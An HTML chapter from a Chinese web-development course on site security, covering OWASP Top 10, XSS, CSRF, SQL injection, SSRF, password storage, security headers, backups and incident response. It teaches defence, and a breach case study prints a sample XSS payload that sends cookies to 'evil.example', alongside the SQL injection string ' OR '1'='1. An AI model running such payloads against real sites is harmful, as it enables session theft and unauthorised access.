@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>14 网站安全、备份与维护 · 网站开发与技术基础</title>
+<meta name="description" content="威胁模型与攻击面、OWASP Top 10、XSS/CSRF/SQL 注入/SSRF、认证与会话安全、安全响应头与 CSP、3-2-1 备份与恢复演练。">
+<link rel="stylesheet" href="../assets/css/main.css">
+</head>
+<body data-root="../" data-page="chapters/security.html" data-title="网站安全、备份与维护">
+<a class="skip-link" href="#main">跳到正文</a>
+<div id="app-shell">
+  <aside id="sidebar" aria-label="全站导航"></aside>
+  <main id="main" class="article">
+    <header class="page-head">
+      <p class="eyebrow">必修 · 模块 14</p>
+      <h1>网站安全、备份与维护</h1>
+      <p class="lede">安全不是「装个插件」，而是一组持续的动作：减少攻击面、正确校验输入、最小化权限、及时更新、保留可恢复的备份、出事时知道先做什么。本章按攻击者的视角组织防御，最后落到可执行的清单。</p>
+      <ul class="meta-list">
+        <li><span>建议投入</span>5–6 小时</li>
+        <li><span>前置知识</span>模块 04、09、12、13</li>
+        <li><span>最后复核</span>2026-11-30</li>
+      </ul>
+    </header>
+
+    <section id="goals">
+      <h2 id="s-学习目标">学习目标</h2>
+      <ul>
+        <li>为一个站点列出资产、攻击面与信任边界，说明最可能被攻击的入口。</li>
+        <li>识别并修复 XSS、CSRF、SQL 注入与 SSRF 四类常见漏洞。</li>
+        <li>正确存储密码、管理会话，配置登录限流与多因素认证。</li>
+        <li>配置 HSTS、CSP 等安全响应头，并解释每一条的作用与代价。</li>
+        <li>制定 3-2-1 备份策略，完成一次真实恢复演练。</li>
+        <li>在站点被入侵后按「遏制 → 清除 → 恢复 → 复盘」处置，而不是只删文件。</li>
+      </ul>
+    </section>
+
+    <section id="prereq">
+      <h2 id="s-前置知识">前置知识</h2>
+      <p>模块 04 的 HTTPS、模块 09 的认证与 API、模块 12 的服务器与权限、模块 13 的插件生态。安全问题的根因往往在這些基础里，而不是某个「安全插件」。</p>
+    </section>
+
+    <section id="concepts">
+      <h2 id="s-核心概念">核心概念</h2>
+
+      <h3 id="s-威胁模型Threat-Model">威胁模型（Threat Model）</h3>
+      <p>威胁模型是对「谁、为什么、从哪里、如何攻击」的结构化描述。最简单的做法是回答四个问题：我们要保护什么（数据、账户、声誉、可用性）？谁能接触它（访客、注册用户、管理员、第三方服务、内部人员）？他们可能从哪里进入（登录、上传、搜索、API、插件、服务器端口）？得手后会怎样（窃取、篡改、勒索、跳转、挖矿）？</p>
+      <p>没有威胁模型的安全工作会变成「看到清单就勾」。先确定资产与边界，才知道哪些措施值得做。</p>
+
+      <h3 id="s-攻击面Attack-Surface">攻击面（Attack Surface）</h3>
+      <p>所有可被外部输入影响的入口：表单、URL 参数、Cookie、上传、API、Webhook、第三方脚本、管理后台、开放端口、DNS、依赖包。每增加一个插件、一个接口、一个子域，攻击面就扩大一点。安全的第一步不是「加防护」，而是「减少不必要的东西」。</p>
+
+      <h3 id="s-纵深防御与最小权限">纵深防御与最小权限</h3>
+      <p>纵深防御假设某一层会失效：即使 WAF 被绕过，应用仍校验输入；即使应用被攻破，数据库账号也只有必要权限；即使数据被拿走，备份仍在异地。最小权限要求每个账号、进程、服务只拥有完成工作所需的最低权限，避免「一处失守，全站沦陷」。</p>
+
+      <h3 id="s-OWASP-Top-102021">OWASP Top 10（2021）</h3>
+      <div class="table-wrap">
+        <table>
+          <caption>表 14-1 OWASP Top 10 与本站对应章节</caption>
+          <thead><tr><th>编号</th><th>风险</th><th>典型表现</th><th>对应内容</th></tr></thead>
+          <tbody>
+            <tr><td>A01</td><td>访问控制失效</td><td>改 URL 就能看别人订单、越权调用后台接口</td><td>本章权限；模块 09 认证</td></tr>
+            <tr><td>A02</td><td>加密机制失效</td><td>明文传输、弱哈希存密码、HTTP 站点</td><td>模块 04；本章密码存储</td></tr>
+            <tr><td>A03</td><td>注入</td><td>SQL 注入、命令注入、模板注入</td><td>本章 SQL 注入</td></tr>
+            <tr><td>A04</td><td>不安全设计</td><td>找回密码可枚举、优惠券可无限领取</td><td>本章威胁建模</td></tr>
+            <tr><td>A05</td><td>安全配置错误</td><td>默认口令、目录列表、调试模式上线</td><td>模块 12；本章响应头</td></tr>
+            <tr><td>A06</td><td>易受攻击的组件</td><td>过期插件、含漏洞的依赖包</td><td>模块 13；本章更新</td></tr>
+            <tr><td>A07</td><td>身份认证失败</td><td>弱口令、无限制尝试、会话不过期</td><td>本章认证</td></tr>
+            <tr><td>A08</td><td>软件与数据完整性失效</td><td>引用未校验的 CDN 脚本、自动更新被投毒</td><td>本章供应链</td></tr>
+            <tr><td>A09</td><td>日志与监控不足</td><td>被入侵数周才发现</td><td>本章监控与响应</td></tr>
+            <tr><td>A10</td><td>服务端请求伪造</td><td>让服务器去访问内网地址或云元数据</td><td>本章 SSRF</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </section>
+
+    <section id="mechanics">
+      <h2 id="s-底层原理与运行机制">底层原理与运行机制</h2>
+
+      <h3 id="s-XSS让脚本在别人的浏览器里执行">XSS：让脚本在别人的浏览器里执行</h3>
+      <p>XSS 的本质是「用户输入被当成代码」。存储型 XSS 把恶意内容存进数据库（评论、昵称、商品描述），所有访问者中招；反射型把 payload 放在 URL 参数里，诱导点击；DOM 型由前端脚本把不可信数据写入 <code>innerHTML</code> 等危险位置。</p>
+      <p>防御的核心是<strong>输出编码</strong>：根据插入位置（HTML 文本、属性、JavaScript、URL）做对应转义，而不是在输入时删几个字符。富文本需要白名单过滤（如 DOMPurify），不能只靠正则。CSP 是第二道防线，能限制脚本来源，但不能替代编码。</p>
+      <pre data-lang="javascript"><code>// 危险：用户输入被当作 HTML 解析
+commentEl.innerHTML = userInput;
+
+// 安全：作为纯文本插入
+commentEl.textContent = userInput;
+
+// 必须渲染富文本时，用白名单清洗
+commentEl.innerHTML = DOMPurify.sanitize(userHtml);</code></pre>
+
+      <h3 id="s-CSRF借用户的手发请求">CSRF：借用户的手发请求</h3>
+      <p>用户已登录 A 站，浏览器带有 A 的 Cookie；访问恶意 B 站时，B 自动向 A 提交一个请求，浏览器会带上 A 的 Cookie，A 以为这是用户本人的操作。防御：Cookie 设 <code>SameSite=Lax</code> 或 <code>Strict</code>；对状态变更请求校验 CSRF Token；校验 <code>Origin</code>/<code>Referer</code>；不要用 GET 执行写操作。</p>
+      <p>注意：CORS 不能防 CSRF。CORS 限制的是「读取响应」，而 CSRF 只需要「请求被执行」。两者解决不同问题。</p>
+
+      <h3 id="s-SQL-注入让数据变成指令">SQL 注入：让数据变成指令</h3>
+      <p>把用户输入拼进 SQL 字符串，攻击者就能改变语义，例如 <code>' OR '1'='1</code> 绕过登录，或用 <code>UNION</code> 读取其他表。防御是参数化查询（预编译），让输入永远作为数据而不是语法。</p>
+      <pre data-lang="javascript"><code>// 危险：字符串拼接
+db.query(`SELECT * FROM users WHERE email = '${email}'`);
+
+// 安全：参数占位符（以常见驱动为例）
+db.query("SELECT * FROM users WHERE email = ?", [email]);</code></pre>
+      <p>ORM 也不能自动免疫：拼接原生 SQL、把用户输入当列名或排序字段，同样会注入。列名与排序方向必须用白名单映射。</p>
+
+      <h3 id="s-SSRF让服务器替你访问内网">SSRF：让服务器替你访问内网</h3>
+      <p>应用提供「抓取图片」「预览链接」「Webhook 测试」等功能时，如果直接请求用户提供的 URL，攻击者可以让服务器访问 <code>127.0.0.1</code>、内网数据库管理页，或云厂商元数据地址（常见 <code>169.254.169.254</code>）窃取凭据。防御：协议与域名白名单、禁止私网与链路本地地址、限制重定向、独立出口网络、最小权限的实例角色。</p>
+      <p>仅用正则判断「是否以 http 开头」不够，攻击者可用十进制 IP、IPv6 映射、DNS 重绑定绕过。解析后校验真实 IP，并在请求时再次校验。</p>
+
+      <h3 id="s-认证会话与密码存储">认证、会话与密码存储</h3>
+      <p>密码必须用慢哈希：Argon2id、bcrypt 或 scrypt，带随机盐与可调成本；不要用 MD5/SHA-1，也不要加密后存（可逆即等于泄露）。登录接口要限流、失败延迟、记录来源；管理员开启多因素认证。会话 ID 必须随机、足够长，登录后轮换，退出时服务端失效。</p>
+      <p>「忘记密码」是最容易被忽视的入口：重置令牌要一次性、短有效期、绑定用户；响应不要泄露邮箱是否存在；重置后使旧会话失效。很多账户接管并不是破解密码，而是利用重置流程的逻辑漏洞。</p>
+
+      <h3 id="s-安全响应头与-CSP">安全响应头与 CSP</h3>
+      <pre data-lang="nginx"><code>add_header Strict-Transport-Security "max-age=31536000; includeSubDomains" always;
+add_header X-Content-Type-Options "nosniff" always;
+add_header Referrer-Policy "strict-origin-when-cross-origin" always;
+add_header Content-Security-Policy "default-src 'self'; img-src 'self' data: https://cdn.example.com; script-src 'self' 'nonce-随机值'; frame-ancestors 'none'; base-uri 'self'; form-action 'self'" always;
+add_header Permissions-Policy "camera=(), microphone=(), geolocation=()" always;</code></pre>
+      <p>HSTS 强制 HTTPS，防降级；<code>nosniff</code> 阻止浏览器猜测 MIME 类型；Referrer-Policy 控制来源信息泄露；CSP 限制资源来源与内联脚本；<code>frame-ancestors</code> 防点击劫持；Permissions-Policy 关闭不需要的浏览器能力。</p>
+      <p>CSP 上线要渐进：先 <code>Content-Security-Policy-Report-Only</code> 收集违规报告，修完再强制。直接上严格策略会把站点打挂。注意 Nginx 的 <code>add_header</code> 继承规则：子 location 一旦定义了自己的 <code>add_header</code>，父级的头不会自动继承，需要重复声明。</p>
+
+      <h3 id="s-依赖插件与供应链">依赖、插件与供应链</h3>
+      <p>大部分 WordPress 入侵来自过期插件或破解主题；大部分 Node 项目风险来自间接依赖。措施：删除不用的插件与主题；只从官方源安装；开启自动安全更新（核心与安全补丁）；用锁文件固定版本；定期运行依赖漏洞扫描；关注安全公告。第三方脚本（统计、客服、广告）要评估必要性，使用 SRI 或 CSP 限制来源。</p>
+
+      <h3 id="s-备份3-2-1-与可恢复性">备份：3-2-1 与可恢复性</h3>
+      <p>3 份数据、2 种介质、1 份异地。备份要包含数据库、上传文件、主题/插件、配置文件与证书私钥（加密保存）。保留多代版本，防止「备份了被加密后的数据」。备份文件加密、限制访问，并定期做恢复演练。</p>
+      <p>恢复演练要记录：从哪份备份恢复、耗时多久、缺哪些数据、恢复后哪些功能需要重新配置。没有演练的备份只是「以为有备份」。对 WordPress，推荐用插件做定时备份到异地对象存储，同时保留一份手动导出。</p>
+
+      <h3 id="s-监控日志与事件响应">监控、日志与事件响应</h3>
+      <p>至少监控：站点可用性（外部探针）、证书到期、磁盘与内存、5xx 比例、登录失败次数、文件变更。日志集中保存，保留时间满足排查与合规要求，但不要记录密码、令牌与完整身份证号。</p>
+      <p>被入侵后的顺序：<strong>遏制</strong>（断开外网/改密码/撤销密钥，先止血）→ <strong>取证</strong>（保留日志与样本，不要急着重装）→ <strong>清除</strong>（删除后门、重装核心文件、更新插件）→ <strong>恢复</strong>（从干净备份恢复，重置所有凭据）→ <strong>复盘</strong>（入口、影响、改进）。只删可见的恶意文件，通常会留下后门。</p>
+
+      <figure class="figure">
+        <svg viewBox="0 0 720 250" role="img" aria-label="纵深防御分层：网络边界、传输安全、身份认证、输入校验、数据权限、备份与监控">
+          <g font-family="Inter, Microsoft YaHei, sans-serif">
+            <g>
+              <rect x="20" y="40" width="104" height="120" rx="7" fill="#eff6ff" stroke="#bfdbfe"></rect>
+              <text x="72" y="66" font-size="11" fill="#1e40af" font-weight="600" text-anchor="middle">网络边界</text>
+              <text x="72" y="88" font-size="9.5" fill="#64748b" text-anchor="middle">防火墙</text>
+              <text x="72" y="104" font-size="9.5" fill="#64748b" text-anchor="middle">WAF / DDoS</text>
+              <text x="72" y="120" font-size="9.5" fill="#64748b" text-anchor="middle">最小端口</text>
+            </g>
+            <g>
+              <rect x="138" y="40" width="104" height="120" rx="7" fill="#ffffff" stroke="#cbd5e1"></rect>
+              <text x="190" y="66" font-size="11" fill="#172033" font-weight="600" text-anchor="middle">传输</text>
+              <text x="190" y="88" font-size="9.5" fill="#64748b" text-anchor="middle">TLS 1.2+</text>
+              <text x="190" y="104" font-size="9.5" fill="#64748b" text-anchor="middle">HSTS</text>
+              <text x="190" y="120" font-size="9.5" fill="#64748b" text-anchor="middle">证书监控</text>
+            </g>
+            <g>
+              <rect x="256" y="40" width="104" height="120" rx="7" fill="#ffffff" stroke="#cbd5e1"></rect>
+              <text x="308" y="66" font-size="11" fill="#172033" font-weight="600" text-anchor="middle">身份</text>
+              <text x="308" y="88" font-size="9.5" fill="#64748b" text-anchor="middle">强哈希</text>
+              <text x="308" y="104" font-size="9.5" fill="#64748b" text-anchor="middle">MFA / 限流</text>
+              <text x="308" y="120" font-size="9.5" fill="#64748b" text-anchor="middle">会话轮换</text>
+            </g>
+            <g>
+              <rect x="374" y="40" width="104" height="120" rx="7" fill="#ffffff" stroke="#cbd5e1"></rect>
+              <text x="426" y="66" font-size="11" fill="#172033" font-weight="600" text-anchor="middle">输入与输出</text>
+              <text x="426" y="88" font-size="9.5" fill="#64748b" text-anchor="middle">参数化查询</text>
+              <text x="426" y="104" font-size="9.5" fill="#64748b" text-anchor="middle">输出编码</text>
+              <text x="426" y="120" font-size="9.5" fill="#64748b" text-anchor="middle">CSP</text>
+            </g>
+            <g>
+              <rect x="492" y="40" width="104" height="120" rx="7" fill="#ffffff" stroke="#cbd5e1"></rect>
+              <text x="544" y="66" font-size="11" fill="#172033" font-weight="600" text-anchor="middle">数据权限</text>
+              <text x="544" y="88" font-size="9.5" fill="#64748b" text-anchor="middle">最小权限</text>
+              <text x="544" y="104" font-size="9.5" fill="#64748b" text-anchor="middle">行级校验</text>
+              <text x="544" y="120" font-size="9.5" fill="#64748b" text-anchor="middle">加密存储</text>
+            </g>
+            <g>
+              <rect x="610" y="40" width="94" height="120" rx="7" fill="#ecfdf5" stroke="#99f6e4"></rect>
+              <text x="657" y="66" font-size="11" fill="#0f766e" font-weight="600" text-anchor="middle">恢复</text>
+              <text x="657" y="88" font-size="9.5" fill="#64748b" text-anchor="middle">3-2-1</text>
+              <text x="657" y="104" font-size="9.5" fill="#64748b" text-anchor="middle">演练</text>
+              <text x="657" y="120" font-size="9.5" fill="#64748b" text-anchor="middle">监控告警</text>
+            </g>
+            <text x="20" y="196" font-size="10.5" fill="#64748b">假设每一层都可能失效：WAF 被绕过时，应用仍要校验；应用被攻破时，数据库账号仍只能读必要的表。</text>
+            <text x="20" y="218" font-size="10.5" fill="#94a3b8">安全的目标不是「零风险」，而是「把风险降到可接受，并且出事能恢复」。</text>
+          </g>
+        </svg>
+        <figcaption><b>图 14-1</b> 纵深防御。多数真实入侵不是攻破最强的一层，而是找到了最弱的一环。</figcaption>
+      </figure>
+    </section>
+
+    <section id="relations">
+      <h2 id="s-技术之间的关系">技术之间的关系</h2>
+      <p>安全贯穿所有模块：DNS 劫持（03）、证书与 TLS（04）、XSS 与 DOM（08）、权限与接口（09）、数据泄露（10）、服务器端口（12）、插件漏洞（13）。备份与监控属于运维闭环，和性能监控共用同一套告警体系（15）。</p>
+      <p>一个实用判断：任何「用户可控」的输入，都必须经过校验、编码或参数化；任何「默认可访问」的资源，都必须显式授权。把这两句话落实到代码与配置里，能挡住大部分常见问题。</p>
+    </section>
+
+    <section id="cases">
+      <h2 id="s-实际案例">实际案例</h2>
+
+      <h3 id="s-案例-1评论区-XSS-窃取会话">案例 1：评论区 XSS 窃取会话</h3>
+      <p>博客允许 HTML 评论，前端把内容直接写入 <code>innerHTML</code>。攻击者提交 <code>&lt;img src=x onerror="fetch('https://evil.example/steal?c='+document.cookie)"&gt;</code>，管理员打开审核页时会话 Cookie 被发走。若 Cookie 没有 <code>HttpOnly</code>，攻击者可直接冒用登录。</p>
+      <p>修复组合：评论渲染改为 <code>textContent</code> 或白名单清洗；会话 Cookie 加 <code>HttpOnly; Secure; SameSite=Lax</code>；配置 CSP 禁止内联脚本与未知域；审核页与前台分域。单靠任何一项都不够，但组合后攻击成本显著提高。</p>
+
+      <h3 id="s-案例-2弱口令--过期插件站点变成跳转站">案例 2：弱口令 + 过期插件，站点变成跳转站</h3>
+      <p>WordPress 后台使用 <code>admin/123456</code>，一个两年未更新的插件存在文件上传漏洞。攻击者上传 WebShell，修改 <code>wp-config.php</code> 与主题文件，对搜索引擎返回赌博页面，对普通用户正常显示。站长直到流量下降才发现。</p>
+      <p>处置：先断外网、改所有密码与密钥、保留日志；比对核心文件校验和，删除后门；从入侵前的备份恢复；更新核心、主题与插件；开启 MFA 与登录限流；加文件完整性监控。事后必须回答「从哪个入口进来、还留了什么」，否则很快会再次被入侵。</p>
+    </section>
+
+    <section id="practice">
+      <h2 id="s-实际操作练习">实际操作练习</h2>
+      <div class="exercise">
+        <header>练习 14-1 · 做一次安全与恢复审计</header>
+        <div>
+          <h4>目标</h4>
+          <p>用清单审计一个真实站点，完成一次 CSP 观察与一次备份恢复。</p>
+          <h4>准备</h4>
+          <ul>
+            <li>你有权限管理的站点（自己的 WordPress 或静态站）。</li>
+            <li>浏览器 DevTools、<code>curl</code>、可用的备份工具。</li>
+          </ul>
+          <h4>步骤</h4>
+          <ol>
+            <li>用 <code>curl -I</code> 检查 HSTS、CSP、<code>X-Content-Type-Options</code>、<code>Referrer-Policy</code> 是否存在。</li>
+            <li>在 DevTools → Application → Cookies 查看会话 Cookie 是否带 <code>HttpOnly</code>、<code>Secure</code>、<code>SameSite</code>。</li>
+            <li>列出所有插件/依赖及最后更新时间，标出 6 个月未更新的项。</li>
+            <li>用 <code>Content-Security-Policy-Report-Only</code> 部署一版策略，观察控制台违规报告，修掉内联脚本。</li>
+            <li>执行一次完整备份，记录文件大小与存放位置；在测试环境恢复并核对文章数、图片数、管理员账号。</li>
+            <li>模拟删除一篇测试文章，用备份恢复，记录耗时。</li>
+            <li>检查服务器开放端口：<code>ss -lntp</code>，确认数据库与缓存未对公网开放。</li>
+          </ol>
+          <h4>预期结果</h4>
+          <p>你能给出一份带优先级的整改清单；CSP 观察期有报告但站点可用；备份能在可接受时间内恢复。</p>
+          <h4>验收标准</h4>
+          <ul class="checklist">
+            <li>至少修复一项高危问题（默认口令、过期插件、缺失安全头）。</li>
+            <li>恢复后的数据与备份时点一致。</li>
+            <li>能说出三项「如果明天被入侵，我会先做什么」。</li>
+          </ul>
+          <h4>常见错误与解决</h4>
+          <ul>
+            <li><strong>恢复后打不开：</strong>域名/路径变化导致配置不匹配，检查 <code>siteurl</code> 与数据库连接。</li>
+            <li><strong>CSP 让页面样式失效：</strong>先放宽 <code>style-src</code>，逐步替换内联样式，不要一次性全禁。</li>
+            <li><strong>备份文件就在 Web 根目录：</strong>可能被直接下载，移到 Web 根之外或对象存储。</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <section id="pitfalls">
+      <h2 id="s-易错点与故障排查">易错点与故障排查</h2>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>现象 / 误区</th><th>可能原因</th><th>验证方式</th><th>解决办法</th></tr></thead>
+          <tbody>
+            <tr><td>「装了安全插件就安全了」</td><td>插件只能覆盖部分场景</td><td>检查配置、权限、依赖</td><td>按纵深防御逐层加固</td></tr>
+            <tr><td>用 <code>innerHTML</code> 渲染用户内容</td><td>XSS 入口</td><td>搜索代码中的 innerHTML</td><td>textContent 或白名单清洗</td></tr>
+            <tr><td>登录接口可无限尝试</td><td>缺少限流与锁定</td><td>用脚本试错观察响应</td><td>限流、延迟、MFA、告警</td></tr>
+            <tr><td>备份在同一个磁盘</td><td>不是异地，灾难时一起丢</td><td>检查备份路径</td><td>3-2-1，至少一份异地/对象存储</td></tr>
+            <tr><td>只删恶意文件就恢复上线</td><td>后门与凭据仍在</td><td>文件完整性、进程、计划任务</td><td>重装核心、重置凭据、从干净备份恢复</td></tr>
+            <tr><td>把 CORS 当 CSRF 防御</td><td>概念混淆</td><td>—</td><td>SameSite + Token + Origin 校验</td></tr>
+            <tr><td>调试模式上线</td><td>泄露路径与 SQL</td><td>访问错误页</td><td>关闭 debug，统一错误页</td></tr>
+          </tbody>
+        </table>
+      </div>
+    </section>
+
+    <section id="quiz" class="quiz">
+      <h2 id="s-知识检查">知识检查</h2>
+
+      <div class="qa">
+        <p class="q-label">基础 1</p>
+        <p class="q-text">XSS 与 CSRF 的区别是什么？</p>
+        <details><summary>查看答案</summary><div class="answer"><p>XSS 是把恶意脚本注入页面并在他人浏览器执行，目标是窃取数据或冒用会话；CSRF 是诱导已登录用户向目标站发送请求，利用浏览器自动携带 Cookie，目标是执行操作。防御分别是输出编码/CSP 与 SameSite/Token/Origin 校验。</p></div></details>
+      </div>
+
+      <div class="qa">
+        <p class="q-label">基础 2</p>
+        <p class="q-text">为什么密码不能用 SHA-256 直接哈希？</p>
+        <details><summary>查看答案</summary><div class="answer"><p>通用哈希速度太快，攻击者可高速暴力枚举；且无盐时可用彩虹表。应使用 Argon2id、bcrypt、scrypt 等慢哈希，带随机盐与可调成本，使每次尝试都昂贵。</p></div></details>
+      </div>
+
+      <div class="qa">
+        <p class="q-label">基础 3</p>
+        <p class="q-text">3-2-1 备份原则指什么？</p>
+        <details><summary>查看答案</summary><div class="answer"><p>至少 3 份数据、2 种不同介质、1 份异地保存。目的是防止单点故障、勒索软件与物理灾难同时摧毁所有副本；还必须定期做恢复演练。</p></div></details>
+      </div>
+
+      <div class="qa">
+        <p class="q-label">应用 1</p>
+        <p class="q-text">一个「图片抓取」接口接收用户 URL，可能有什么风险？如何限制？</p>
+        <details><summary>查看答案</summary><div class="answer"><p>SSRF：攻击者可让服务器访问内网服务或云元数据。限制：只允许 http/https、域名白名单、解析后校验 IP 并拒绝私网/链路本地地址、禁止或限制重定向、使用独立出口与最小权限角色、设置超时与响应大小上限。</p></div></details>
+      </div>
+
+      <div class="qa">
+        <p class="q-label">应用 2</p>
+        <p class="q-text">站点全站 HTTPS，但用户仍被插入广告。可能原因有哪些？</p>
+        <details><summary>查看答案</summary><div class="answer"><p>浏览器扩展或本地恶意软件注入；第三方脚本被篡改；服务器/CDN 被入侵；DNS 被劫持到持有有效证书的中间人（较少见，需证书透明度监控）。HTTPS 保证传输不被中途篡改，但不能保证页面引用的第三方脚本善意，也不能防止终端被控制。</p></div></details>
+      </div>
+
+      <div class="qa">
+        <p class="q-label">综合</p>
+        <p class="q-text">发现 WordPress 站被植入后门，搜索引擎标记「危险」。请写出 24 小时内的处置顺序。</p>
+        <details><summary>查看答案</summary><div class="answer"><p>① 遏制：备份现场日志，暂时下线或限制访问，改所有管理员/数据库/FTP/API 密码，撤销旧密钥；② 取证：查访问日志、文件修改时间、计划任务、异常管理员账号；③ 清除：用官方包重装核心，删除未使用主题/插件，比对校验和，清除后门；④ 恢复：从入侵前干净备份恢复内容，更新全部组件，开启 MFA 与 WAF；⑤ 验证：外部扫描、搜索控制台申请复核；⑥ 复盘：入口、影响范围、监控缺口。不要只删可见文件就重新上线。</p></div></details>
+      </div>
+    </section>
+
+    <section id="summary">
+      <h2 id="s-本章总结">本章总结</h2>
+      <ul>
+        <li><strong>核心概念：</strong>威胁模型、攻击面、纵深防御、最小权限、3-2-1、事件响应。</li>
+        <li><strong>必须记住：</strong>输出编码防 XSS、参数化查询防注入、SameSite/Token 防 CSRF、白名单防 SSRF。</li>
+        <li><strong>必须理解：</strong>HTTPS 只保护传输；备份必须可恢复；入侵处置要先遏制再清除。</li>
+        <li><strong>必须能做：</strong>配置安全响应头、审计插件与端口、完成一次恢复演练。</li>
+        <li><strong>下一章：</strong>在安全的前提下，让站点更快、更稳。</li>
+      </ul>
+    </section>
+
+    <section id="refs" class="refs">
+      <h2 id="s-参考资料">参考资料</h2>
+      <ul>
+        <li><a href="https://owasp.org/www-project-top-ten/" target="_blank" rel="noopener">OWASP Top 10</a>——2021 版风险分类与案例。</li>
+        <li><a href="https://cheatsheetseries.owasp.org/" target="_blank" rel="noopener">OWASP Cheat Sheet Series</a>——XSS、CSRF、SQL 注入、认证、会话管理的具体防御。</li>
+        <li><a href="https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP" target="_blank" rel="noopener">MDN: Content Security Policy</a>——指令、报告与部署策略。</li>
+        <li><a href="https://www.rfc-editor.org/rfc/rfc6797.html" target="_blank" rel="noopener">RFC 6797: HSTS</a>（IETF，2012-11）。</li>
+        <li><a href="https://www.cisa.gov/cybersecurity-best-practices" target="_blank" rel="noopener">CISA: Cybersecurity Best Practices</a>——备份、事件响应与基础卫生。</li>
+      </ul>
+    </section>
+  </main>
+  <aside id="toc-panel" aria-label="本页辅助导航"></aside>
+</div>
+<script src="../assets/js/nav-data.js"></script>
+<script src="../assets/js/app.js"></script>
+</body>
+</html>
